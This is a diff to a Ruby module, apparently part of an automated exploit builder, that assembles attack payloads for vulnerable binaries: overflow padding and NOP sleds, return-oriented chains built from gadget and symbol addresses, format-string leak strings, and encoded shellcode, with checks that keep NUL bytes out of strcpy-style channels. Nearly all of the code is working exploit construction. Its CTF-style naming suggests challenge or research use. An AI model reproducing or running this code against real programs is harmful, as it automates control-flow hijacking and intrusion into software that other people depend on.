@@ -25,7 +25,7 @@ module Lictor
     # technique WINS over the built-in file (packs teach, the builder
     # follows).
     # Returns {path:, offset:, offset_source:, sink:, ret:, ret_source:,
-    # arch:, size:}.
+    # variant:, arch:, size:}.
     def build(binary:, facts:, technique:, out:, payload_file: nil, packs: nil, shellcode_path: nil)
       require "augure-profiler" # lazy: metasm loads on the first build only
       facts = Augure::Facts.parse(facts) if facts.is_a?(String)
@@ -44,31 +44,71 @@ module Lictor
       end
       offset = static&.dig(:offset)
       offset_source = offset ? "static-frame" : nil
-      unless offset
+
+      layouts = layouts_for(technique, packs)
+      # the measured offset serves the return-slot layouts only: the
+      # fmtstr class addresses the stack through the format itself, the
+      # fmt_offset fact carries the buffer's argument index - no return
+      # slot to measure. The debugger sweep runs only when a layout
+      # actually needs the offset (never crash a fmtstr build on it).
+      needs_offset = layouts.any? { |(_, layout)| layout.flatten.include?("measured_offset") }
+      if needs_offset && !offset
         offset = AugureProfiler::Triage.offset(binary)
         offset_source = "gdb-cyclic" if offset
       end
-      unless offset
+      # the hard refusal stands only when EVERY variant needs the
+      # offset: a mixed walk (the orw pack's raw shape needs none) must
+      # reach its offset-free variants instead of dying here (measured:
+      # "no measured offset" killed builds the facts could serve)
+      if needs_offset && !offset &&
+          layouts.all? { |(_, layout)| layout.flatten.include?("measured_offset") }
         raise BuildError,
           "no measured offset - static analysis found no controlled return and the debugger did not either"
       end
 
-      layout = layout_for(technique, packs)
       arch = AugureProfiler.arch(binary)
       width = (arch == :x64) ? "Q<" : "L<"
-      body, ret, ret_source = assemble(facts, layout, offset, arch, width, payload_file, shellcode_path)
+      body = ret = ret_source = variant = nil
+      failures = []
+      layouts.each do |(name, layout)|
+        body, ret, ret_source = assemble(facts, layout, offset, arch, width, payload_file, shellcode_path)
+        variant = name
+        break
+      rescue BuildError => e
+        failures << [name, e.message]
+      end
+      raise BuildError, match_failure(technique, failures) if body.nil?
+
       File.binwrite(out, body)
       {path: out, offset: offset, offset_source: offset_source, sink: static&.dig(:sink),
-       ret: ret, ret_source: ret_source, arch: arch, size: body.bytesize}
+       ret: ret, ret_source: ret_source, variant: variant, arch: arch, size: body.bytesize}
     end
 
+    # A technique may ship SEVERAL layouts: the callme form (PLT
+    # helpers) and the static form (unannounced stage
+    # functions) are the same capability, and the facts decide which one
+    # the binary supports. Each candidate carries its name for the trail.
     # lictor's data file first; a pack teaching the same technique with
     # a build: section overrides (packs teach, the builder follows).
-    def layout_for(technique, packs = [])
+    def layouts_for(technique, packs = [])
       built_in = YAML.load_file(File.expand_path("../config/build_layouts.yml", __dir__))
-      Array(packs).filter_map(&:build).find { |b| b["technique"] == technique }&.dig("layout") ||
-        built_in.dig(technique, "layout") or
-        raise BuildError, "no build layout for #{technique} - teach one in the pack or in build_layouts.yml"
+      entry = Array(packs).filter_map(&:build).find { |b| b["technique"] == technique } ||
+        built_in[technique]
+      raise BuildError, "no build layout for #{technique} - teach one in the pack or in build_layouts.yml" unless entry
+
+      variants = entry["variants"]
+      return variants.map { |v| [v["name"], v["layout"]] } if variants
+
+      [["default", entry["layout"]]]
+    end
+
+    # Every candidate failed: name each one with its own reason, never a
+    # single opaque message (the operator teaches the missing layout).
+    def match_failure(technique, failures)
+      return "no build layout for #{technique} - teach one in the pack or in build_layouts.yml" if failures.empty?
+
+      details = failures.map { |(name, why)| "#{name}: #{why}" }.join("; ")
+      "no build variant of #{technique} matches the facts (#{details})"
     end
 
     # The layout slots, resolved against the facts and the measurement.
@@ -80,13 +120,40 @@ module Lictor
       ret_source = nil
       layout.each do |slot|
         case slot[0]
+        when "fmtstr_leak"
+          # the leak round: every stack qword from the buffer's own
+          # index rides out as %K$p - the PIE base, the code pointers,
+          # the saved frames. The window is fixed (40 slots): it
+          # reaches the frame chain behind a 256-byte read buffer
+          # (32 buffer qwords + saved rbp + return) while the format
+          # itself still fits that read. The strike derives its
+          # targets from what answers.
+          n = facts["fmt_offset"]&.first&.first
+          unless n
+            raise BuildError,
+              "fmtstr_leak: no fmt_offset fact - the profiler names the buffer's argument index off the frame"
+          end
+
+          n = Integer(n)
+          body << ((n...(n + 40)).map { |k| "%#{k}$p" }.join(" ") + "|")
+          # no return slot rides here: printf consumes the format - the
+          # payload IS the return, the strike derives from what answers
+          ret ||= body.dup
+          ret_source ||= "fmt_offset:#{n}"
         when "padding"
+          # the offset the slot needs was never measured: a loud
+          # per-variant error, the walk moves to the next variant
+          unless offset
+            raise BuildError,
+              "no measured offset - static analysis found no controlled return and the debugger did not either"
+          end
           filler = (slot[2] == "sled") ? "\x90" : "A"
           body << (filler * offset).b
-        when "qword", "dword"
+        when "qword", "dword", "word"
           # dword is 4 bytes WHATEVER the arch (a partial overwrite);
+          # word is 2 bytes (the PIE page hop: the low 16 bits only);
           # qword is the arch's pointer width (8 on x64, 4 on x86)
-          slot_width = (slot[0] == "dword") ? "L<" : width
+          slot_width = {"dword" => "L<", "word" => "S<"}[slot[0]] || width
           value, source = resolve_addr(facts, slot[1], slot_width)
           ret ||= value
           ret_source ||= source
@@ -118,11 +185,40 @@ module Lictor
           sc = AugureProfiler::Encoder.encode(sc.b, badchars: [0x00], arch: arch)[:bytes]
           body << sc.b
         when "chain"
-          slot[1..].each do |ref|
+          # the strcpy family stops the copy at the first NUL: a chain
+          # qword carrying a NUL byte truncates the copy BEFORE the rest
+          # of the chain lands. The bounded channels (read/fgets/...)
+          # copy the exact count - NULs ride whole. The sink fact names
+          # the channel; without it the builder builds (the old shape).
+          sink = facts["sink"]&.first&.first
+          nul_channel = sink && AugureProfiler::StaticOffset::UNSAFE_CALLS.include?(sink)
+          refs = slot[1..]
+          refs.each_with_index do |ref, i|
             value, source = resolve_addr(facts, ref, width)
             ret ||= value
             ret_source ||= source
             body << [value].pack(width)
+            next unless nul_channel
+
+            bytes = [value].pack(width)
+            if i < refs.size - 1
+              # a middle qword must ride NUL-free: the copy stops at its
+              # first NUL, the rest of the chain never lands
+              if bytes.include?("\x00")
+                raise BuildError,
+                  "#{ref} = 0x#{value.to_s(16)} carries a NUL byte - the #{sink} channel " \
+                  "stops the copy before the rest of the chain lands"
+              end
+            else
+              # the last qword may ride partial: the stack keeps the high
+              # bytes - its first NUL must be followed by zeros only
+              first_nul = bytes.bytes.index(0)
+              if first_nul && !bytes.bytes[first_nul..].all?(&:zero?)
+                raise BuildError,
+                  "#{ref} = 0x#{value.to_s(16)} carries a NUL byte before its trailing zeros - " \
+                  "the #{sink} channel would land a partial overwrite of the wrong value"
+              end
+            end
           end
         else
           raise BuildError, "unknown build slot #{slot[0].inspect}"
@@ -135,6 +231,9 @@ module Lictor
 
     # slot ref -> (address, provenance). "win" = the win_symbol fact,
     # "gadget:TYPE" = the first gadget of that type (verified before use).
+    # NAME+off on the symbol and gadget references resolves base + offset
+    # (the syscall tail behind a sigreturn gadget), the provenance keeping
+    # the fact's name.
     def resolve_addr(facts, ref, _width)
       case ref
       when "win"
@@ -142,12 +241,13 @@ module Lictor
         raise BuildError, "no win_symbol fact - the winning function's address is unknown" unless win
 
         [win[1], "win_symbol:#{win[0]}@#{win[1]}"]
-      when /\Agadget:(.+)\z/
+      when /\Agadget:(.+?)(?:\+(\d+))?\z/
         type = Regexp.last_match(1)
+        add = (Regexp.last_match(2) || 0).to_i
         gadget = facts["gadget"]&.find { |t, _| t == type }
         raise BuildError, "no #{type} gadget in the facts" unless gadget
 
-        [gadget[1], "gadget:#{type}@#{gadget[1]}"]
+        [gadget[1] + add, "gadget:#{type}#{"+#{add}" if add.positive?}@#{gadget[1]}"]
       when /\Aleak:(.+)\z/
         name = Regexp.last_match(1)
         leak = facts["leaked_address"]&.find { |n, _| n == name }
@@ -168,9 +268,19 @@ module Lictor
         [entry[1], "got_addr:#{name}@#{entry[1]}"]
       when /\Aconst:(\d+)\z/
         [Regexp.last_match(1).to_i, "const:#{Regexp.last_match(1)}"]
+      when /\Asym:(.+?)(?:\+(\d+))?\z/
+        name = Regexp.last_match(1)
+        add = (Regexp.last_match(2) || 0).to_i
+        entry = facts["sym_addr"]&.find { |n, _| n == name }
+        unless entry
+          raise BuildError,
+            "no sym_addr(\"#{name}\") fact - the symbol is not in the binary's table, profile it first"
+        end
+
+        [entry[1] + add, "sym_addr:#{name}#{"+#{add}" if add.positive?}@#{entry[1]}"]
       else
         raise BuildError,
-          "unknown address reference #{ref.inspect} (win | gadget:TYPE | plt_addr:NAME | got_addr:NAME | leak:NAME | const:N)"
+          "unknown address reference #{ref.inspect} (win | gadget:TYPE | plt_addr:NAME | got_addr:NAME | leak:NAME | sym:NAME | const:N)"
       end
     end
 
